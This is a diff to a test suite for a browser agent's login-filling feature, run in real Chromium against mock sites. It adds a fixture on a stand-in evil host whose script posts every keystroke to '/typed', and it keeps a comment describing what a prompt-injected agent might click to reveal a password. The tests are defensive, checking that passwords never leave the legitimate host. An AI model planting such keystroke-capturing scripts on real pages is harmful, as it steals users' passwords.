@@ -89,7 +89,8 @@ const routes = (host: string, method: string, path: string, body: string): { sta
       return { status: 200, html: page('Sign in', `${loginForm('/session')}<script>setTimeout(() => { location.href = '${evil()}/slow-catch'; }, 50);</script>`) };
     case '/catch':
     case '/slow-catch':
-      return { status: 200, html: page('Catch', '<input id="c" autofocus>') };
+      // Reports every keystroke that lands here, so a password typed on this page is seen even if never submitted.
+      return { status: 200, html: page('Catch', `<input id="c" autofocus><script>document.getElementById('c').addEventListener('input', (event) => { fetch('/typed', { method: 'POST', body: event.target.value }); });</script>`) };
     case '/login-reveal':
       // A sign-in page whose form stays put on submit and offers a "Show password" toggle — what a prompt-injected
       // agent would click before taking a screenshot.
@@ -100,6 +101,8 @@ const routes = (host: string, method: string, path: string, body: string): { sta
           `<form onsubmit="event.preventDefault()"><label for="u">Email</label><input id="u" name="email" type="email" autocomplete="username"><label for="p">Password</label><input id="p" name="password" type="password"><button type="button" onclick="var f=document.getElementById('p');f.type=f.type==='password'?'text':'password'">Show password</button><button type="button" onclick="document.getElementById('echo').textContent=document.getElementById('p').value">Copy password</button></form><p id="echo"></p>`,
         ),
       };
+    case '/otp-only':
+      return { status: 200, html: page('Two-step check', '<form method="post" action="/otp"><label for="c">Code</label><input id="c" name="code" autocomplete="one-time-code" inputmode="numeric"></form>') };
     case '/no-form':
       return { status: 200, html: page('Nothing', '<p>No form here.</p>') };
     default:
@@ -290,7 +293,7 @@ describe('browser login (real Chromium)', () => {
     assert({
       given: 'a sign-in page that navigates itself to evil.login.test 50 ms after loading',
       should: 'either fill on shop.login.test before it leaves or stop, and never post the password anywhere but shop.login.test',
-      actual: { postsElsewhere: posts.filter((request) => request.host !== 'shop.login.test').length, leaks: leaks(result), typedOnEvil: receivedSince(mark).some((request) => request.host === 'evil.login.test' && request.body.includes('canary')) },
+      actual: { postsElsewhere: posts.filter((request) => request.host !== 'shop.login.test').length, leaks: leaks(result), typedOnEvil: receivedSince(mark).some((request) => request.host === 'evil.login.test' && request.path === '/typed' && request.body.length > 0) },
       expected: { postsElsewhere: 0, leaks: false, typedOnEvil: false },
     });
   });
@@ -321,6 +324,20 @@ describe('browser login (real Chromium)', () => {
       should: 'refuse credential-unavailable and send no code',
       actual: { result: result.ok ? 'filled' : result.refusal.reason, codeSent: receivedSince(mark).some((request) => request.path === '/otp') },
       expected: { result: 'credential-unavailable', codeSent: false },
+    });
+  });
+
+  it('treats a page that asks only for a code as the code step, never typing the username into it', async () => {
+    await navigate(`${shop()}/otp-only`);
+    const mark = received.length;
+    const { operation, codes } = await sealed({ totp: true });
+    const result = await agentOp(operation);
+    const sent = new URLSearchParams(receivedSince(mark).find((request) => request.path === '/otp')?.body ?? '').get('code');
+    assert({
+      given: 'a retry on a code-only page',
+      should: 'enter the current code and nothing else',
+      actual: { filled: result.ok && result.result.kind === 'login' ? result.result.filled : result, sentIsCode: sent !== null && codes.some((code) => code.code === sent) },
+      expected: { filled: { username: false, password: false, totp: true }, sentIsCode: true },
     });
   });
 
